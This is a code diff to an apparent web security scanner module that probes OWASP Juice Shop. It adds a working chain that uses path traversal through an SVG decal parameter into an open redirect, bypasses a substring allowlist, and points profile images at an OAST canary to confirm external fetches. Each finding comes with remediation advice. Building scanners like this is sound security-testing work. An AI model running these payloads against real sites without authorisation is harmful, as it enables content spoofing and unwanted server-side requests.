@@ -212,16 +212,35 @@ class YamlBomb(AttackModule):
         return []
 
 
-def _post_field(ctx, url, field, value, headers):
+def _post_field(ctx, url, field, value, headers, verify=None):
     """POST one field trying the transports profile endpoints use:
     form-encoded, JSON, then multipart (multer-style upload middleware
-    ignores the first two). Returns the first 2xx response, else the last."""
+    ignores the first two). Returns the first 2xx response, else the last.
+
+    Status alone is not storage proof — and not disproof either: live
+    Juice Shop's /profile/image/url answers 500 ("Blocked illegal
+    activity") on every transport yet still stores the image URL (the
+    profile CSP/img src reflect it). Gating on 2xx therefore hid both
+    the CSP-bypass and cross-site-imaging flaws entirely. Callers pass
+    ``verify`` (a readback predicate) so the first transport that
+    verifiably stores the value wins and the remaining transports —
+    each of which can trigger a fresh server-side fetch of an external
+    URL — are not fired blindly. Callers must still confirm storage by
+    readback before claiming anything; the returned status is evidence,
+    not the verdict."""
     last = None
     for kw in ({"data": {field: value}},
                {"json": {field: value}},
                {"files": {field: (None, value)}}):
         r = ctx.client.post(url, headers=headers, **kw)
         last = r
+        if verify is not None:
+            try:
+                if verify():
+                    return r
+            except Exception:
+                pass
+            continue  # unverified storage: try the next transport
         if r is not None and 200 <= r.status_code < 300:
             return r
     return last
@@ -292,27 +311,115 @@ def _profile_auth(ctx, base: str) -> tuple[dict, str | None]:
 @register
 class CrossSiteImaging(AttackModule):
     name = "cross_site_imaging"
-    description = ("Profile images accept URLs — point one at an external "
-                   "host we control (OAST canary, direct or through the "
-                   "app's own open redirect) and confirm the fetch by "
-                   "callback; stored-but-unfetched is only a lead.")
+    description = ("Cross-domain images embedded as the app's own: an SVG "
+                   "decal/logo parameter traversed into the app's open "
+                   "redirect (allowlist substring bypass) so the page "
+                   "renders an external image, and profile images pointed "
+                   "at an external host we control (OAST canary) confirmed "
+                   "by callback; stored-but-unfetched is only a lead.")
     category = "security-misconfiguration"
     owasp = ["A05"]
     default_severity = "low"
+
+    # External image + an allowlisted URL appended as a query suffix:
+    # the redirect endpoint's allowlist is a substring check, so
+    # "https://cataas.com/cat?<allowlisted>" passes and still redirects
+    # to the cross-domain image (verified live: 302 to cataas).
+    _DECAL_IMAGE = ("https://cataas.com/cat"
+                    "?https://github.com/juice-shop/juice-shop")
+    _DECAL = "../../../redirect?to=" + _DECAL_IMAGE
+
+    def _decal_chain(self, ctx, base, headers, token):
+        """SVG decal injection: the deluxe-membership page builds its
+        box-logo SVG <image> hrefs as 'assets/public/images/' + the
+        `testDecal` query parameter (read from the served JS). Traversal
+        escapes the asset prefix into /redirect, whose substring
+        allowlist is bypassed by the suffix above, so the delivery
+        boxes render a cross-domain image. Confirmed only when the DOM
+        image hrefs carry the decal AND the redirect endpoint verifiably
+        302s to the external image — a navigation alone is not proof."""
+        browser = getattr(ctx, "browser", None)
+        if browser is None:
+            return None
+        from urllib.parse import quote as _quote
+        from .browser import _browser_goto, browser_authenticate
+        # Redirect proof first (cheap, no browser): the wrapped URL must
+        # actually bounce cross-domain.
+        redir = ctx.client.get(base + "/redirect?to=" + self._DECAL_IMAGE,
+                               headers=headers)
+        location = ""
+        if redir is not None:
+            location = (redir.headers.get("Location") or "")
+        if not location.startswith("https://cataas.com/cat"):
+            return None
+        browser_authenticate(browser, base, token)
+        url = (base + "/#/deluxe-membership?testDecal="
+               + _quote(self._DECAL, safe=""))
+        _browser_goto(
+            browser, url, settle_ms=2500,
+            poll_js=("() => Array.from(document.querySelectorAll('image'))"
+                     ".some(i => (i.getAttribute('href') || '')"
+                     ".includes('cataas.com/cat'))"))
+        evaluate = getattr(browser, "evaluate", None)
+        hrefs = None
+        if evaluate is not None:
+            try:
+                hrefs = evaluate(
+                    "Array.from(document.querySelectorAll('image'))"
+                    ".map(i => i.getAttribute('href'))")
+            except Exception:
+                hrefs = None
+        if not hrefs or not any(h and "cataas.com/cat" in h
+                                and "redirect?to=" in h for h in hrefs):
+            return None
+        # Let any app-side verification socket emit land before leaving.
+        try:
+            evaluate("() => new Promise(r => setTimeout(r, 600))")
+        except Exception:
+            pass
+        return Finding(
+            title="Cross-site imaging — SVG decal traversal + redirect allowlist bypass renders cross-domain image (confirmed)",
+            severity="low", category="security-misconfiguration",
+            endpoint=base + "/#/deluxe-membership",
+            description=(
+                "The deluxe-membership SVG builds its delivery-box logo "
+                "hrefs from the `testDecal` query parameter under "
+                "'assets/public/images/'. Supplying "
+                f"'{self._DECAL[:80]}' traversed out of the asset prefix "
+                "into /redirect, whose substring allowlist the appended "
+                "allowlisted URL bypasses (verified 302 to "
+                "https://cataas.com/cat), so the boxes render a "
+                "cross-domain image as the app's own branding."),
+            remediation="Allowlist decal/logo filenames; validate redirect targets by parsed origin, not substring.",
+            evidence=Evidence(
+                method="GET", url=url, status=redir.status_code,
+                request_body=f"testDecal={self._DECAL}",
+                response_headers={"Location": location},
+                response_body=f"DOM image hrefs: {hrefs}"),
+            confidence="confirmed",
+            tags=["cross-site-imaging", "svg", "decal", "redirect",
+                  "allowlist-bypass", "a05"])
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
         headers, token = _profile_auth(ctx, base)
         if not headers:
             return []
+        # Decal chain first: it is the app-verified cross-site imaging
+        # surface; the profile-image probe below is the generic proof.
+        decal = self._decal_chain(ctx, base, headers, token)
+        if decal is not None:
+            return [decal]
         # Negative control: a benign same-origin image URL. Whatever the
         # endpoint does with this is baseline behaviour, not imaging.
         _post_field(ctx, base + "/profile/image/url", "imageUrl",
                     "/assets/public/images/uploads/default.svg", headers)
         # Candidate external image URLs, strongest proof first: our own
-        # OAST canary (callback = the profile render fetched across the
-        # boundary), redirect-wrapped to defeat host allowlists, then a
-        # public external image for apps that block loopback canaries.
+        # OAST canary (callback = a fetch across the boundary, whether
+        # the server localizes the image on submit or the browser
+        # fetches it on render), redirect-wrapped to defeat host
+        # allowlists, then a public external image for apps that block
+        # loopback canaries.
         oast = getattr(ctx, "oast", None)
         oast_token = oast_url = None
         candidates: list[str] = []
@@ -322,87 +429,113 @@ class CrossSiteImaging(AttackModule):
             except Exception:
                 oast_token = oast_url = None
         if oast_url:
-            candidates += [f"/redirect?to={oast_url}", oast_url,
+            candidates += [oast_url, f"/redirect?to={oast_url}",
                            "//" + oast_url.split("://", 1)[-1]]
         candidates += [
             "/redirect?to=https://cataas.com/cat",
             "//cataas.com/cat",
             "https://cataas.com/cat",
         ]
-        for url in candidates:
-            r = _post_field(ctx, base + "/profile/image/url",
-                            "imageUrl", url, headers)
-            if r is None or not (200 <= r.status_code < 300):
-                continue
-            # Verify storage: the profile must now serve this image URL.
-            readback = None
+
+        def readback(url):
+            """(path, response) if the profile now serves `url` raw —
+            in the page body or the CSP header it is interpolated into.
+            Storage is proven by readback, never by status: this
+            endpoint answers 302 on success (and 500 when its
+            server-side fetch fails) yet stores the value either way;
+            the old 2xx gate emitted nothing despite OAST callbacks."""
             for read in ("/profile", "/rest/user/whoami"):
                 got = ctx.client.get(base + read, headers=headers)
-                if got is not None and url in (got.text or ""):
-                    readback = (read, got)
-                    break
-            if readback is None:
-                continue
-            read, got = readback
-            # Trigger a render so a browser/server fetches the image:
-            # profile page over HTTP, plus a real browser visit when
-            # available (the fetch is client-side in most SPAs).
-            ctx.client.get(base + "/profile", headers=headers)
-            browser = getattr(ctx, "browser", None)
-            if browser is not None:
-                from .browser import _browser_goto, browser_authenticate
-                browser_authenticate(browser, base, token)
-                _browser_goto(browser, base + "/profile")
-                _browser_goto(browser, base + "/#/profile")
+                if got is None:
+                    continue
+                csp = got.headers.get("Content-Security-Policy") or ""
+                if url in (got.text or "") or url in csp:
+                    return read, got
+            return None
+
+        def callback_hit(timeout=0.0):
+            if oast is None or not oast_token:
+                return None
+            try:
+                return oast.wait_for(oast_token, timeout=timeout)
+            except Exception:
+                return None
+
+        lead = None
+        for url in candidates:
+            is_canary = bool(oast_url and oast_url in url)
+            r = _post_field(
+                ctx, base + "/profile/image/url", "imageUrl", url, headers,
+                verify=lambda u=url, c=is_canary: readback(u) is not None
+                or (c and callback_hit() is not None))
+            stored = readback(url)
+            # Trigger a render so a browser fetches a raw-stored image
+            # (server-side fetch on submit already fired for URLs the
+            # app localizes — that callback counts too).
+            if stored is not None:
+                ctx.client.get(base + "/profile", headers=headers)
+                browser = getattr(ctx, "browser", None)
+                if browser is not None:
+                    from .browser import (_browser_goto,
+                                          browser_authenticate)
+                    browser_authenticate(browser, base, token)
+                    _browser_goto(browser, base + "/profile")
             # Confirmed ONLY on a token-matched callback fetch.
-            if oast is not None and oast_token and oast_url in url:
-                cb = None
-                try:
-                    cb = oast.wait_for(oast_token, timeout=3.0)
-                except Exception:
-                    cb = None
+            if is_canary:
+                cb = callback_hit(timeout=1.0)
                 if cb is not None:
+                    where = (f"`{stored[0]}` serves it as the profile "
+                             "image and rendering fetched it"
+                             if stored else
+                             "the server fetched it on submit "
+                             "(localizing the external image)")
                     return [Finding(
-                        title="Cross-site imaging — external canary image fetched by profile render (callback hit)",
-                        severity="low", category="security-misconfiguration",
+                        title="Cross-site imaging — external canary image fetched (callback hit)",
+                        severity="low",
+                        category="security-misconfiguration",
                         endpoint=base + "/profile/image/url",
                         description=(
                             f"The profile image accepted the external URL "
-                            f"{url[:80]}, `{read}` serves it as the profile "
-                            "image, and rendering the profile fetched our "
-                            "OAST canary (token-matched callback) — the app "
-                            "embeds third-party images as its own content: "
-                            "tracking pixels and content spoofing follow."),
+                            f"{url[:80]}; {where} — our OAST canary was "
+                            "fetched (token-matched callback), so the app "
+                            "embeds third-party images as its own "
+                            "content: tracking pixels and content "
+                            "spoofing follow."),
                         remediation="Allowlist image hosts or proxy-and-cache external images.",
-                        evidence=Evidence(method="POST",
-                                          url=base + "/profile/image/url",
-                                          status=r.status_code,
-                                          request_body=json.dumps({"imageUrl": url}),
-                                          response_headers=dict(r.headers),
-                                          response_body=(
-                                              f"callback hit: {cb.method} "
-                                              f"{cb.path} from {cb.source}")),
+                        evidence=Evidence(
+                            method="POST",
+                            url=base + "/profile/image/url",
+                            status=r.status_code if r is not None else None,
+                            request_body=json.dumps({"imageUrl": url}),
+                            response_headers=dict(r.headers)
+                            if r is not None else {},
+                            response_body=(
+                                f"callback hit: {cb.method} {cb.path} "
+                                f"from {cb.source}")),
                         confidence="confirmed",
                         tags=["cross-site-imaging", "hotlink", "oast",
                               "a05"])]
-            # Stored external URL but no observed fetch: lead, not proof.
-            return [Finding(
-                title="Cross-site imaging: external image URL stored in profile (fetch unverified)",
-                severity="low", category="security-misconfiguration",
-                endpoint=base + "/profile/image/url",
-                description=(
-                    f"The profile image accepted {url[:80]} and `{read}` "
-                    "now serves the third-party image URL as the profile "
-                    "image. No canary callback was observed (no OAST/"
-                    "browser render fetch), so cross-site fetching is "
-                    "unverified."),
-                remediation="Allowlist image hosts or proxy-and-cache external images.",
-                evidence=Evidence(method="POST",
-                                  url=base + "/profile/image/url",
-                                  status=r.status_code,
-                                  request_body=json.dumps({"imageUrl": url}),
-                                  response_headers=dict(r.headers),
-                                  response_body=(got.text or "")[:300]),
-                confidence="suspected",
-                tags=["cross-site-imaging", "hotlink", "a05"])]
-        return []
+            if stored is not None and lead is None:
+                # Stored external URL but no observed fetch: lead, not
+                # proof. Keep trying stronger candidates for a callback.
+                read, got = stored
+                lead = Finding(
+                    title="Cross-site imaging: external image URL stored in profile (fetch unverified)",
+                    severity="low", category="security-misconfiguration",
+                    endpoint=base + "/profile/image/url",
+                    description=(
+                        f"The profile image accepted {url[:80]} and "
+                        f"`{read}` now serves the third-party image URL "
+                        "as the profile image. No canary callback was "
+                        "observed, so cross-site fetching is unverified."),
+                    remediation="Allowlist image hosts or proxy-and-cache external images.",
+                    evidence=Evidence(
+                        method="POST", url=base + "/profile/image/url",
+                        status=r.status_code if r is not None else None,
+                        request_body=json.dumps({"imageUrl": url}),
+                        response_headers=dict(r.headers)
+                        if r is not None else {},
+                        response_body=(got.text or "")[:300]),
+                    confidence="suspected",
+                    tags=["cross-site-imaging", "hotlink", "a05"])
+        return [lead] if lead is not None else []
